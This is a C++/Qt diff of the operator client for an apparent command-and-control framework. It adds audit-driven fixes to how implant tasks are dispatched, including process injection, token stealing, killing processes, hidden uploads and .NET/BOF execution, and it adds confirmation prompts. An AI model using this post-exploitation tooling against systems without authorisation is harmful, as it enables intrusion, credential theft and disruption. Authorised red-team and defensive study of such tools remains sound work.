+            if (dotnet.value(QStringLiteral("name")).toString() != source) {
+                continue;
+            }
+            resolvedId = jsonId(dotnet.value(QStringLiteral("id")));
+            resolvedName = source;
+            break;
+        }
         if (resolvedId == 0) {
+            const int separator = source.indexOf(QLatin1Char('@'));
+            const QString sourceName =
+                separator < 0 ? source : source.left(separator);
+            const QString sourceVersion =
+                separator < 0 ? QString() : source.mid(separator + 1);
             for (const QJsonValue &value : m_dotnets) {
                 const QJsonObject dotnet = value.toObject();
                 if (dotnet.value(QStringLiteral("name")).toString() != sourceName) {
@@ -2798,12 +3678,18 @@ void MainWindow::parseCommand(const QString &line, const QString &agentId,
                 if (!sourceVersion.isEmpty() && version != sourceVersion) {
                     continue;
                 }
-                resolvedId = static_cast<qint64>(
-                    dotnet.value(QStringLiteral("id")).toDouble());
-                resolvedName = separator < 0
-                                   ? source
+                resolvedId = jsonId(dotnet.value(QStringLiteral("id")));
+                resolvedName =
+                    separator < 0 ? source
                                    : sourceName + QLatin1Char('@') + sourceVersion;
                 break;
+            }
+        }
+        if (resolvedId == 0) {
+            bool ok = false;
+            const qint64 dotnetId = source.toLongLong(&ok);
+            if (ok && dotnetId > 0) {
+                resolvedId = dotnetId;
             }
         }
         if (resolvedId == 0) {
@@ -2816,24 +3702,32 @@ void MainWindow::parseCommand(const QString &line, const QString &agentId,
         // The file itself is resolved server-side at dispatch (the
         // dotnets table's bytes ride TK_DATA, the bof precedent); the
         // mode rides TK_PATH and argv the args list.
-        type = QStringLiteral("dotnet");
-        args.insert(QStringLiteral("mode"), mode);
-        args.insert(QStringLiteral("dotnet_id"), resolvedId);
+        outType = QStringLiteral("dotnet");
+        outArgs.insert(QStringLiteral("mode"), mode);
+        outArgs.insert(QStringLiteral("dotnet_id"), resolvedId);
         if (tokens.size() > 2) {
             QJsonArray argList;
             for (int i = 2; i < tokens.size(); ++i) {
                 argList.append(tokens.at(i));
             }
-            args.insert(QStringLiteral("args"), argList);
+            outArgs.insert(QStringLiteral("args"), argList);
         }
         say(QStringLiteral("dotnet %1: %2 (%3)")
                 .arg(mode,
-                     resolvedName.isEmpty() ? QString::number(resolvedId) : resolvedName,
+                     resolvedName.isEmpty() ? QString::number(resolvedId)
+                                            : resolvedName,
                      QString::number(resolvedId)));
     } else {
         say(
             QStringLiteral("unknown command: %1 — type 'help' for the list").arg(cmd));
+        return;
     }
+
+    // The whole command validated: hand the task to the caller. Every
+    // error path above returned BEFORE this point, so a usage error can
+    // never leave a partial task behind (audit §2.1).
+    type = outType;
+    args = outArgs;
 }
 
 // The `timeloop` wrapper (docs/protocol.md "TimeLoop"): subcommands plus
@@ -2850,8 +3744,17 @@ void MainWindow::runTimeloop(const QString &rest, const QString &agentId)
             appendAgentLog(agentId, text);
         }
     };
+    // Unterminated-quote detection (audit §6.4 — see parseCommand).
+    auto checkedTokens = [&say](const QString &rest) -> QStringList {
+        bool ok = true;
+        const QStringList tokens = tokenizeArgs(rest, &ok);
+        if (!ok) {
+            say(QStringLiteral("unterminated quote in command line"));
+        }
+        return tokens;
+    };
 
-    const QStringList tokens = tokenizeArgs(rest);
+    const QStringList tokens = checkedTokens(rest);
     if (tokens.isEmpty()) {
         say(QStringLiteral("usage: timeloop <count> <interval_sec> <command...> "
                           "| timeloop list | timeloop stop <id>"));
@@ -2870,7 +3773,10 @@ void MainWindow::runTimeloop(const QString &rest, const QString &agentId)
             say(QStringLiteral("usage: timeloop stop <id>"));
             return;
         }
-        m_api.deleteLoop(id); // confirmation lands via loopDeleted
+        // The originating agent rides the confirmation (audit §7.4):
+        // "stopped" lands in THIS implant's console even if the
+        // selection moved while the request was in flight.
+        m_api.deleteLoop(id, agentId);
         return;
     }
 
@@ -2923,13 +3829,16 @@ void MainWindow::runTimeloop(const QString &rest, const QString &agentId)
     // Register the dispatch like a direct command: the FIRST iteration's
     // task events match it and render beacon-style. Later iterations
     // carry the server's args.loop tag instead (matched by
-    // loopIterationOf in the task_complete handler).
+    // loopIterationOf in the task_complete handler). Like direct
+    // commands, the entry is stamped with the created task's id by the
+    // creation announcement and rolled back on a failed creation
+    // (audit §2.2).
     ConsoleDispatch dispatch;
     dispatch.agentId = agentId;
     dispatch.type = type;
     dispatch.args = args;
     m_consoleDispatches.append(dispatch);
-    while (m_consoleDispatches.size() > 64) {
+    while (m_consoleDispatches.size() > 256) {
         m_consoleDispatches.removeFirst();
     }
     m_api.createLoop(agentId, type, args, count, intervalSec);
@@ -3088,33 +3997,54 @@ void MainWindow::showAgentsMenu(const QPoint &pos)
 // Picks an agent's row in the agents table by id. The table's current row
 // IS the app's selection: the command bar, console, bottom panels and the
 // graph highlight all hang off it (onAgentRowChanged), so every surface
-// that wants to select an implant funnels through here.
-void MainWindow::selectAgentRow(const QString &agentId)
+// that wants to select an implant funnels through here. Returns false
+// when no row carries the id — the graph's node handlers abort their
+// quick actions then, instead of acting on the PREVIOUS selection (audit
+// §3.3: a node created from a hub event can be clicked before the REST
+// refresh has added its row).
+bool MainWindow::selectAgentRow(const QString &agentId)
 {
     if (agentId.isEmpty()) {
-        return;
+        return false;
     }
     for (int r = 0; r < m_agentsTable->rowCount(); ++r) {
         QTableWidgetItem *item = m_agentsTable->item(r, 0);
         if (item && item->data(Qt::UserRole).toString() == agentId) {
             m_agentsTable->setCurrentCell(r, 0);
-            return;
+            return true;
         }
     }
+    return false;
 }
 
 // A graph node click is a table selection — the command bar, console and
-// bottom panels follow through the one selection path.
+// bottom panels follow through the one selection path. When the row is
+// not there yet (the node arrived from a hub event before the agents
+// refresh landed), the click asks for a refresh instead of silently
+// keeping the previous selection (audit §3.3).
 void MainWindow::onGraphAgentSelected(const QString &agentId)
 {
-    selectAgentRow(agentId);
+    if (!selectAgentRow(agentId)) {
+        scheduleAgentRefresh();
+        showStatusMessage(QStringLiteral("agent %1 not in the table yet — "
+                                         "refreshing")
+                              .arg(agentId),
+                          kStatusNoticeMs);
+    }
 }
 
 // Double-click: select + put that implant's console on screen (the Console
 // tab shows the SELECTED implant's log; re-dock it if it was closed).
 void MainWindow::onGraphAgentOpen(const QString &agentId)
 {
-    selectAgentRow(agentId);
+    if (!selectAgentRow(agentId)) {
+        scheduleAgentRefresh();
+        showStatusMessage(QStringLiteral("agent %1 not in the table yet — "
+                                         "refreshing")
+                              .arg(agentId),
+                          kStatusNoticeMs);
+        return;
+    }
     if (m_consolePage) {
         showTab(m_consolePage);
     }
@@ -3122,10 +4052,19 @@ void MainWindow::onGraphAgentOpen(const QString &agentId)
 }
 
 // Right-click on a graph node: select it, then the shared quick actions
-// plus the graph-only ones (open console, copy id).
+// plus the graph-only ones (open console, copy id). The quick actions
+// read the SELECTION when they fire, so a failed selection would point
+// them at the previous implant: abort the menu instead (audit §3.3).
 void MainWindow::onGraphAgentMenu(const QString &agentId, const QPoint &globalPos)
 {
-    selectAgentRow(agentId);
+    if (!selectAgentRow(agentId)) {
+        scheduleAgentRefresh();
+        showStatusMessage(QStringLiteral("agent %1 not in the table yet — "
+                                         "refreshing")
+                              .arg(agentId),
+                          kStatusNoticeMs);
+        return;
+    }
     QMenu menu(this);
     auto *consoleAction = menu.addAction(QStringLiteral("Open console"));
     consoleAction->setToolTip(QStringLiteral(
@@ -3239,62 +4178,95 @@ void MainWindow::quickActionKill()
     if (m_selectedAgentId.isEmpty()) {
         return;
     }
+    // Destructive quick action (audit §6.1): the implant exits after its
+    // next check-in — confirm with the exact target before dispatching,
+    // like every other kill/delete surface.
+    if (!confirmDestructive(
+            this, QStringLiteral("Kill implant"),
+            QStringLiteral("Kill the implant on agent %1? It reports once "
+                           "more, then exits (the row stays until deleted).")
+                .arg(m_selectedAgentId))) {
+        return;
+    }
     // The typed-command path: echoes "> kill", registers the dispatch so
-    // the implant's final report renders beacon-style. The implant exits
-    // after that check-in; the row goes stale until it is deleted.
+    // the implant's final report renders beacon-style.
     runCommandLine(QStringLiteral("kill"));
 }
 
 // The "Inject" submenu's dialog: target PID + which server payload to
 // ship. The typed command `inject <method> <pid> <payload_id>` covers the
 // same ground (including a local blob file instead of a payload id); the
-// dialog just makes the common case point-and-click.
-void MainWindow::quickActionInject(const QString &method, qint64 prefillPid)
+// dialog just makes the common case point-and-click. *agentId* is the
+// implant the process tree belongs to: the dispatch targets it even if
+// the selection moved while the dialog was open (audit §3.3).
+void MainWindow::quickActionInject(const QString &method, qint64 prefillPid,
+                                   const QString &agentId)
 {
-    if (m_selectedAgentId.isEmpty()) {
+    const QString target =
+        agentId.isEmpty() ? m_selectedAgentId : agentId;
+    if (target.isEmpty()) {
         return;
+    }
+    if (target != m_selectedAgentId) {
+        // Best effort: follow the action's implant so the console/prompt
+        // show it; the dispatch itself uses the explicit id either way.
+        selectAgentRow(target);
     }
     QDialog dialog(this);
     dialog.setObjectName(QStringLiteral("injectDialog"));
-    const QString target =
-        m_selectedAgentName.isEmpty() ? m_selectedAgentId : m_selectedAgentName;
-    frameDialog(&dialog, QStringLiteral("Inject into %1").arg(target));
+    const QString targetName =
+        m_selectedAgentName.isEmpty() ? target : m_selectedAgentName;
+    frameDialog(&dialog, QStringLiteral("Inject into %1").arg(targetName));
 
     auto *form = new QFormLayout;
     auto *pidSpin = new QSpinBox;
     pidSpin->setObjectName(QStringLiteral("injectPidSpin"));
-    pidSpin->setRange(1, 4194303); // the Windows PID space
+    // The wire PID space is u32; QSpinBox is int-based, so the range
+    // goes as high as it allows (the old 4194303 cap SILENTLY clamped
+    // larger, legal PIDs onto a different process — audit §6.5).
+    pidSpin->setRange(1, 2147483647);
     // Right-clicking a process row seeds the target; otherwise the
     // operator types it. setValue clamps into the spin's range.
-    pidSpin->setValue(prefillPid > 0 ? prefillPid : 1000);
+    pidSpin->setValue(prefillPid > 0 ? qMin<qint64>(prefillPid, 2147483647)
+                                     : 1000);
     form->addRow(QStringLiteral("Target PID"), pidSpin);
 
+    // Only READY 'bin' payloads are shippable: the server reads the
+    // payload's built 'bin' artifact at dispatch time (api.cr), so
+    // building/failed rows and non-bin artifacts 400'd every pick
+    // (audit §6.4).
     auto *payloadCombo = new QComboBox;
     payloadCombo->setObjectName(QStringLiteral("injectPayloadCombo"));
+    int shippable = 0;
     for (const QJsonValue &value : m_payloads) {
         const QJsonObject payload = value.toObject();
-        const qint64 id =
-            static_cast<qint64>(payload.value(QStringLiteral("id")).toDouble());
+        if (payload.value(QStringLiteral("status")).toString() !=
+                QLatin1String("ready") ||
+            payload.value(QStringLiteral("artifact")).toString() !=
+                QLatin1String("bin")) {
+            continue;
+        }
+        const qint64 id = jsonId(payload.value(QStringLiteral("id")));
         payloadCombo->addItem(
-            QStringLiteral("#%1  %2 (%3, %4)")
-                .arg(id)
+            QStringLiteral("#%1  %2 (%3)")
+                .arg(QString::number(id))
                 .arg(payload.value(QStringLiteral("artifact")).toString())
-                .arg(payload.value(QStringLiteral("arch")).toString())
-                .arg(payload.value(QStringLiteral("status")).toString()),
+                .arg(payload.value(QStringLiteral("arch")).toString()),
             id);
+        ++shippable;
     }
-    if (payloadCombo->count() == 0) {
-        // Nothing to ship: the server reads the payload's built 'bin'
-        // artifact at dispatch time, so an empty list means "build one
-        // first" rather than an error.
+    if (shippable == 0) {
+        // Nothing to ship: an empty list means "build a ready 'bin'
+        // payload first" rather than an error.
         payloadCombo->addItem(
-            QStringLiteral("(no payloads — build one in the Payloads tab)"));
+            QStringLiteral("(no ready 'bin' payloads — build one in the "
+                           "Payloads tab)"));
     } else {
-        // Preselect the row highlighted in the Payloads tab, when any.
+        // Preselect the row highlighted in the Payloads tab, when it is
+        // itself shippable.
         const QJsonObject selected = selectedPayload();
         if (!selected.isEmpty()) {
-            const qint64 selectedId =
-                static_cast<qint64>(selected.value(QStringLiteral("id")).toDouble());
+            const qint64 selectedId = jsonId(selected.value(QStringLiteral("id")));
             for (int i = 0; i < payloadCombo->count(); ++i) {
                 if (payloadCombo->itemData(i).toLongLong() == selectedId) {
                     payloadCombo->setCurrentIndex(i);
@@ -3306,8 +4278,8 @@ void MainWindow::quickActionInject(const QString &method, qint64 prefillPid)
     form->addRow(QStringLiteral("Payload"), payloadCombo);
 
     auto *hint = new QLabel(QStringLiteral(
-        "The server ships the payload's built blob to the implant when the "
-        "task dispatches."));
+        "The server ships the payload's built 'bin' blob to the implant "
+        "when the task dispatches."));
     hint->setWordWrap(true);
     hint->setStyleSheet(QStringLiteral("color: palette(midtext);"));
 
@@ -3318,7 +4290,7 @@ void MainWindow::quickActionInject(const QString &method, qint64 prefillPid)
         QStringLiteral("injectOkButton"));
     // The placeholder item carries no payload id: without a real payload
     // there is nothing to dispatch, so OK stays disabled.
-    buttons->button(QDialogButtonBox::Ok)->setEnabled(!m_payloads.isEmpty());
+    buttons->button(QDialogButtonBox::Ok)->setEnabled(shippable > 0);
     buttons->button(QDialogButtonBox::Cancel)->setObjectName(
         QStringLiteral("injectCancelButton"));
     connect(buttons, &QDialogButtonBox::accepted, &dialog,
@@ -3333,34 +4305,56 @@ void MainWindow::quickActionInject(const QString &method, qint64 prefillPid)
         const qint64 payloadId = payloadCombo->currentData().toLongLong();
         // Back through the typed-command path so the dispatch is echoed
         // and registered: the result renders beacon-style in this
-        // implant's console, exactly like typing it.
+        // implant's console, exactly like typing it. The explicit agent
+        // id keeps the target even if the selection moved.
         runCommandLine(QStringLiteral("inject %1 %2 %3")
                            .arg(method, QString::number(pidSpin->value()),
-                                QString::number(payloadId)));
+                                QString::number(payloadId)),
+                       target);
     }
 }
 
-void MainWindow::quickActionStealToken(qint64 pid)
+void MainWindow::quickActionStealToken(qint64 pid, const QString &agentId)
 {
-    if (m_selectedAgentId.isEmpty() || pid <= 0) {
+    const QString target = agentId.isEmpty() ? m_selectedAgentId : agentId;
+    if (target.isEmpty() || pid <= 0) {
         return;
+    }
+    if (target != m_selectedAgentId) {
+        selectAgentRow(target);
     }
     // Back through the typed-command path so the dispatch is echoed and
     // registered: the token task's output ("stolen <user> ... -> slot n")
     // renders beacon-style in this implant's console, exactly like typing
     // "token steal <pid>". The vaulted token then shows in `token list`.
-    runCommandLine(QStringLiteral("token steal %1").arg(pid));
+    runCommandLine(QStringLiteral("token steal %1").arg(pid), target);
 }
 
-void MainWindow::quickActionKillProcess(qint64 pid)
+void MainWindow::quickActionKillProcess(qint64 pid, const QString &agentId)
 {
-    if (m_selectedAgentId.isEmpty() || pid <= 0) {
+    const QString target = agentId.isEmpty() ? m_selectedAgentId : agentId;
+    if (target.isEmpty() || pid <= 0) {
+        return;
+    }
+    if (target != m_selectedAgentId) {
+        selectAgentRow(target);
+    }
+    // Destructive quick action (audit §6.1): a stale process snapshot
+    // can target a recycled PID, so the confirmation names the exact
+    // target and pid before dispatching.
+    if (!confirmDestructive(
+            this, QStringLiteral("Kill process"),
+            QStringLiteral("Terminate PID %1 on implant %2? A stale process "
+                           "list can name a recycled PID — check the tree "
+                           "first.")
+                .arg(pid)
+                .arg(target))) {
         return;
     }
     // Back through the typed-command path so the dispatch is echoed and
     // registered: the killproc task's output renders beacon-style in this
     // implant's console, exactly like typing "killproc <pid>".
-    runCommandLine(QStringLiteral("killproc %1").arg(pid));
+    runCommandLine(QStringLiteral("killproc %1").arg(pid), target);
 }
 
 // The Files tab asked for a listing: an enum_dir task on the implant that
@@ -3385,11 +4379,17 @@ void MainWindow::onFetchDir(const QString &agentId, const QString &path)
 }
 
 // The Files tab's "Upload…" action: a small dialog picks the local file
-// (and optionally marks it hidden on the implant). The upload itself
-// dispatches through the command bar, so it echoes and renders like a
-// typed `upload` (including its beacon-style result).
-void MainWindow::onFilesUpload(const QString &remoteDir)
+// (and optionally marks it hidden on the implant / keeps an existing
+// remote file intact). The upload itself dispatches through the command
+// bar for the OWNING implant (audit §3.3: the signal's agent id, not
+// whatever is selected when the dialog closes), so it echoes and renders
+// like a typed `upload` (including its beacon-style result).
+void MainWindow::onFilesUpload(const QString &remoteDir, const QString &agentId)
 {
+    const QString target = agentId.isEmpty() ? m_selectedAgentId : agentId;
+    if (target.isEmpty()) {
+        return;
+    }
     QDialog dialog(this);
     frameDialog(&dialog, QStringLiteral("Upload file"));
     auto *layout = new QVBoxLayout(&dialog);
@@ -3403,6 +4403,16 @@ void MainWindow::onFilesUpload(const QString &remoteDir)
     pathRow->addWidget(browseButton);
     auto *hiddenBox = new QCheckBox(QStringLiteral("Make hidden"));
     hiddenBox->setObjectName(QStringLiteral("filesUploadHiddenBox"));
+    // Overwrite is the command-bar default, but a silent clobber of a
+    // same-named remote file is exactly the accident the confirmation
+    // policy exists for (audit §6.1): the checkbox makes the choice
+    // explicit and --no-overwrite keeps the remote file intact.
+    auto *overwriteBox = new QCheckBox(QStringLiteral("Overwrite if it exists"));
+    overwriteBox->setObjectName(QStringLiteral("filesUploadOverwriteBox"));
+    overwriteBox->setChecked(true);
+    overwriteBox->setToolTip(QStringLiteral(
+        "Unchecked: the upload fails on the implant when a file with the\n"
+        "same remote name already exists (--no-overwrite)."));
     auto *targetLabel = new QLabel;
     // "Goes to:" preview — the file keeps its own name inside the shown
     // folder (an empty remoteDir = the implant's session cwd).
@@ -3444,6 +4454,7 @@ void MainWindow::onFilesUpload(const QString &remoteDir)
     layout->addLayout(pathRow);
     layout->addWidget(targetLabel);
     layout->addWidget(hiddenBox);
+    layout->addWidget(overwriteBox);
     layout->addWidget(buttons);
     updateTarget();
     pathEdit->setFocus();
@@ -3457,21 +4468,45 @@ void MainWindow::onFilesUpload(const QString &remoteDir)
     }
     const QFileInfo info(local);
     if (!info.exists() || !info.isFile()) {
+        // Validation failures get the persistent record too (audit §6.9):
+        // with an implant selected the general console is NOT on screen,
+        // so the event-log row is the only lasting trace.
         appendConsole(QStringLiteral("not a file: %1").arg(local));
+        recordClientEvent(QStringLiteral("upload"),
+                          QStringLiteral("not a file: %1").arg(local),
+                          /*bad=*/true);
+        showStatusMessage(QStringLiteral("not a file: %1").arg(local),
+                          kStatusErrorMs);
         return;
     }
-    // Command-bar upload always overwrites; --hidden marks the written
-    // file hidden on the implant (WIRE_UPLOAD_HIDDEN).
-    const QString line = hiddenBox->isChecked()
-                             ? QStringLiteral("upload --hidden \"%1\" \"%2\"")
-                                   .arg(local, targetFor(local))
-                             : QStringLiteral("upload \"%1\" \"%2\"")
-                                   .arg(local, targetFor(local));
-    runCommandLine(line);
+    // --hidden marks the written file hidden on the implant
+    // (WIRE_UPLOAD_HIDDEN); --no-overwrite keeps an existing remote file
+    // intact. Both paths ride as quoted single tokens (the tokenizer
+    // strips the quotes, \" and \\ escape), so spaces — and even quote
+    // characters — in local names survive (audit §6.4).
+    QString line = QStringLiteral("upload");
+    if (hiddenBox->isChecked()) {
+        line += QStringLiteral(" --hidden");
+    }
+    if (!overwriteBox->isChecked()) {
+        line += QStringLiteral(" --no-overwrite");
+    }
+    line += QLatin1Char(' ') + quoteCommand(local) + QLatin1Char(' ') +
+            quoteCommand(targetFor(local));
+    runCommandLine(line, target);
 }
 
 // Recognises a task event as belonging to a command typed into the command
 // bar. `consume` removes the entry (used once, when the result renders).
+//
+// CORRELATION (audit §2.2): the first pass matches the task's exact id
+// against the entries the creation announcements stamped — that is what
+// keeps two operators' identical commands (or a direct command and a
+// TimeLoop body, identical after the loop tag is stripped) from
+// consuming each other's entries. The second pass only considers
+// UN-identified entries (the loose agent/type/args comparison) and
+// stamps them with the task's id, so every later event for that task
+// correlates exactly.
 bool MainWindow::matchConsoleDispatch(const QJsonObject &task, bool consume)
 {
     const QString agentId = task.value(QStringLiteral("agent_id")).toString();
@@ -3481,10 +4516,31 @@ bool MainWindow::matchConsoleDispatch(const QJsonObject &task, bool consume)
     // entries never do — strip it so iterations match the command that
     // started the loop.
     args.remove(QStringLiteral("loop"));
+    const qint64 taskId = jsonId(task.value(QStringLiteral("id")));
+
+    // Pass 1: exact task-id correlation.
+    if (taskId != 0) {
+        for (int i = 0; i < m_consoleDispatches.size(); ++i) {
+            if (m_consoleDispatches.at(i).taskId == taskId) {
+                if (consume) {
+                    m_consoleDispatches.removeAt(i);
+                }
+                return true;
+            }
+        }
+    }
+
+    // Pass 2: un-identified entries only (see the header comment).
     for (int i = 0; i < m_consoleDispatches.size(); ++i) {
-        const ConsoleDispatch &dispatch = m_consoleDispatches.at(i);
+        ConsoleDispatch &dispatch = m_consoleDispatches[i];
+        if (dispatch.taskId != 0) {
+            continue; // already correlated with a different task
+        }
         if (dispatch.agentId == agentId && dispatch.type == type &&
             dispatch.args == args) {
+            if (taskId != 0) {
+                dispatch.taskId = taskId; // stamp for exact matching
+            }
             if (consume) {
                 m_consoleDispatches.removeAt(i);
             }
@@ -3496,26 +4552,35 @@ bool MainWindow::matchConsoleDispatch(const QJsonObject &task, bool consume)
 
 bool MainWindow::eventFilter(QObject *watched, QEvent *event)
 {
-    if (watched == m_rightTabs->tabBar()
-        && (event->type() == QEvent::MouseButtonPress
-            || event->type() == QEvent::MouseButtonRelease)) {
-        handleTabMouse(static_cast<QMouseEvent *>(event));
+    // Both tab strips get the same drag/reorder/detach handling (audit
+    // §6.8): identify which bar the event belongs to and route it with
+    // the strip that owns it.
+    QTabWidget *tabStrip = nullptr;
+    if (watched == m_rightTabs->tabBar()) {
+        tabStrip = m_rightTabs;
+    } else if (watched == m_bottomTabs->tabBar()) {
+        tabStrip = m_bottomTabs;
+    }
+    if (tabStrip && (event->type() == QEvent::MouseButtonPress
+                     || event->type() == QEvent::MouseButtonRelease)) {
+        handleTabMouse(static_cast<QMouseEvent *>(event), tabStrip);
         return false; // Qt handles native tab selection and reordering.
     }
 
     // Tab bar: right-click -> "Detach" menu item for that tab.
-    if (watched == m_rightTabs->tabBar() && event->type() == QEvent::ContextMenu) {
+    if (tabStrip && event->type() == QEvent::ContextMenu) {
         auto *menuEvent = static_cast<QContextMenuEvent *>(event);
-        const int index = m_rightTabs->tabBar()->tabAt(menuEvent->pos());
+        const int index = tabStrip->tabBar()->tabAt(menuEvent->pos());
         if (index >= 0) {
             QMenu menu(this);
             auto *detachAction = menu.addAction(
-                QStringLiteral("Detach \"%1\"").arg(m_rightTabs->tabText(index)));
+                QStringLiteral("Detach \"%1\"").arg(tabStrip->tabText(index)));
             detachAction->setToolTip(
                 QStringLiteral("Opens in its own window; closing that window "
                                "puts the pane back"));
+            const bool bottom = tabStrip == m_bottomTabs;
             connect(detachAction, &QAction::triggered, this,
-                    [this, index]() { detachTabAt(index); });
+                    [this, index, bottom]() { detachTabAt(index, bottom); });
             menu.exec(menuEvent->globalPos());
         }
         return true;
@@ -3528,6 +4593,17 @@ bool MainWindow::eventFilter(QObject *watched, QEvent *event)
         if (it != m_detachedPanes.end()) {
             auto reattach = it.value();
             m_detachedPanes.erase(it);
+            // Drop the reverse index too: the window is about to be
+            // destroyed, and closeDetachedWindowFor() must not hand back
+            // a dangling pointer for it.
+            for (auto own = m_detachedOwners.begin();
+                 own != m_detachedOwners.end();) {
+                if (own.value() == widget) {
+                    own = m_detachedOwners.erase(own);
+                } else {
+                    ++own;
+                }
+            }
             reattach(); // re-parents the pane back; then WA_DeleteOnClose
             return false; // destroys the (now empty) window
         }
@@ -3585,6 +4661,15 @@ bool MainWindow::eventFilter(QObject *watched, QEvent *event)
             if (firstWord == QLatin1String("bof") && space >= 0 &&
                 argStart == space + 1) {
                 const QString token = text.mid(argStart, cur - argStart);
+                // Completion candidates are QUOTED when they carry spaces
+                // (audit §6.4): an unquoted "my object" parses as the
+                // name "my" plus a stray argument "object". The parser's
+                // tokenizer strips the quotes back off.
+                auto quoted = [](const QString &name) {
+                    return name.contains(QLatin1Char(' '))
+                               ? QStringLiteral("\"%1\"").arg(name)
+                               : name;
+                };
                 QStringList matches;
                 for (const QJsonValue &value : m_bofs) {
                     const QString name = value.toObject()
@@ -3600,7 +4685,7 @@ bool MainWindow::eventFilter(QObject *watched, QEvent *event)
                     // Unique candidate: fill it in, and prompt for the
                     // BOF's args with a trailing space when the line ends
                     // at the name.
-                    QString replacement = matches.first();
+                    QString replacement = quoted(matches.first());
                     if (suffix.isEmpty()) {
                         replacement += QLatin1Char(' ');
                     }
@@ -3611,7 +4696,7 @@ bool MainWindow::eventFilter(QObject *watched, QEvent *event)
                 } else if (!matches.isEmpty()) {
                     // Several candidates: extend to the longest common
                     // prefix (when that helps), then list the options.
-                    const QString common = longestCommonPrefix(matches);
+                    const QString common = quoted(longestCommonPrefix(matches));
                     if (common.size() > token.size()) {
                         QString replacement = common;
                         if (suffix.isEmpty()) {
@@ -3666,11 +4751,18 @@ bool MainWindow::eventFilter(QObject *watched, QEvent *event)
                     }
                     matches.sort();
                     const QString suffix = text.mid(cur);
+                    // Quoted when the candidate carries spaces (audit
+                    // §6.4 — same rule as the bof completion above).
+                    auto quoted = [](const QString &name) {
+                        return name.contains(QLatin1Char(' '))
+                                   ? QStringLiteral("\"%1\"").arg(name)
+                                   : name;
+                    };
                     if (matches.size() == 1) {
                         // Unique candidate: fill it in, and prompt for the
                         // next token with a trailing space when the line
                         // ends at it.
-                        QString replacement = matches.first();
+                        QString replacement = quoted(matches.first());
                         if (suffix.isEmpty()) {
                             replacement += QLatin1Char(' ');
                         }
@@ -3681,7 +4773,8 @@ bool MainWindow::eventFilter(QObject *watched, QEvent *event)
                     } else if (!matches.isEmpty()) {
                         // Several candidates: extend to the longest common
                         // prefix (when that helps), then list the options.
-                        const QString common = longestCommonPrefix(matches);
+                        const QString common =
+                            quoted(longestCommonPrefix(matches));
                         if (common.size() > token.size()) {
                             QString replacement = common;
                             if (suffix.isEmpty()) {
@@ -3749,10 +4842,10 @@ void MainWindow::populateTasksTable(const QJsonArray &tasks)
     int row = 0;
     for (const QJsonValue &value : tasks) {
         const QJsonObject task = value.toObject();
-        const double id = task.value(QStringLiteral("id")).toDouble();
+        const qint64 id = jsonId(task.value(QStringLiteral("id")));
 
-        auto *idItem = new QTableWidgetItem(QString::number(id, 'f', 0));
-        idItem->setData(Qt::UserRole, QString::number(id, 'f', 0));
+        auto *idItem = new QTableWidgetItem(QString::number(id));
+        idItem->setData(Qt::UserRole, QString::number(id));
         m_tasksTable->setItem(row, 0, idItem);
         m_tasksTable->setItem(row, 1,
                               new QTableWidgetItem(task.value(QStringLiteral("type")).toString()));
@@ -3764,6 +4857,9 @@ void MainWindow::populateTasksTable(const QJsonArray &tasks)
                               new QTableWidgetItem(task.value(QStringLiteral("completed_at")).toString()));
         row++;
     }
+    // The rows are new: the row-change tracker must not skip the
+    // re-selection's detail fetch (audit §7.4).
+    m_lastRows.insert(m_tasksTable, -1);
 }
 
 void MainWindow::onTaskRowChanged(int row, int)
@@ -3771,6 +4867,13 @@ void MainWindow::onTaskRowChanged(int row, int)
     if (row < 0) {
         return;
     }
+    // A click that only moved the COLUMN within the same row is not a
+    // new selection: the old code re-fetched the task's detail (and
+    // re-rendered it) on every cell click (audit §7.4).
+    if (m_lastRows.value(m_tasksTable, -1) == row) {
+        return;
+    }
+    m_lastRows.insert(m_tasksTable, row);
     QTableWidgetItem *item = m_tasksTable->item(row, 0);
     if (!item) {
         return;
@@ -3783,6 +4886,11 @@ void MainWindow::showTaskResult(const QJsonObject &task, const QJsonValue &resul
 {
     // Results belong to the implant that produced them.
     const QString taskAgent = task.value(QStringLiteral("agent_id")).toString();
+    // The task's OWN status is the primary outcome (audit §2.3): a
+    // missing/null exit code no longer defaults to success, and the
+    // failed state is marked explicitly in every rendering path.
+    const QString status = task.value(QStringLiteral("status")).toString();
+    const bool failed = status == QLatin1String("failed");
 
     QString text;
     // TimeLoop iteration: attribute the output block to its iteration
@@ -3793,26 +4901,30 @@ void MainWindow::showTaskResult(const QJsonObject &task, const QJsonValue &resul
     }
     if (!fromConsole) {
         text += QStringLiteral("--- task %1 (%2) ---\n")
-                    .arg(QString::number(task.value(QStringLiteral("id")).toDouble(), 'f', 0))
+                    .arg(QString::number(jsonId(task.value(QStringLiteral("id")))))
                     .arg(task.value(QStringLiteral("type")).toString());
+    }
+    if (failed) {
+        text += QStringLiteral("[task failed]\n");
     }
     if (!result.isObject()) {
         text += fromConsole
                     ? QStringLiteral("(no result)\n")
                     : QStringLiteral("status: %1 (no result yet)\n")
-                          .arg(task.value(QStringLiteral("status")).toString());
-        appendAgentLog(taskAgent, text);
+                          .arg(status.isEmpty() ? QStringLiteral("unknown")
+                                                : status);
+        appendAgentLogAt(taskAgent, resultStamp(task), text, kLogInfo);
         return;
     }
 
     const QJsonObject obj = result.toObject();
     const QString stdoutText = obj.value(QStringLiteral("stdout")).toString();
     const QString stderrText = obj.value(QStringLiteral("stderr")).toString();
-    const int exitCode =
-        obj.contains(QStringLiteral("exit_code")) &&
-                !obj.value(QStringLiteral("exit_code")).isNull()
-            ? obj.value(QStringLiteral("exit_code")).toInt()
-            : 0;
+    // Exit code: only a PRESENT numeric value counts (audit §2.3 — the
+    // old code defaulted a missing/null exit code to 0, i.e. success).
+    const QJsonValue exitValue = obj.value(QStringLiteral("exit_code"));
+    const bool hasExitCode = exitValue.isDouble();
+    const int exitCode = hasExitCode ? exitValue.toInt() : 0;
 
     // enum_dir results are structured data for the Files browser; the
     // console / Jobs view gets a one-line summary instead of the raw JSON.
@@ -3851,34 +4963,23 @@ void MainWindow::showTaskResult(const QJsonObject &task, const QJsonValue &resul
                 text += QLatin1Char('\n');
             }
         }
-        if (exitCode != 0) {
+        if (hasExitCode && exitCode != 0) {
             text += QStringLiteral("[exit code: %1]\n").arg(exitCode);
         }
-        if (displayStdout.isEmpty() && stderrText.isEmpty() && exitCode == 0) {
-            text += QStringLiteral("(no output)\n");
-        }
-        // A successful cd moves the beacon's working directory — remember
-        // it per agent and show it in the prompt, Cobalt Strike style.
-        if (task.value(QStringLiteral("type")).toString() == QLatin1String("cd") &&
-            exitCode == 0) {
-            const QString path =
-                task.value(QStringLiteral("args")).toObject()
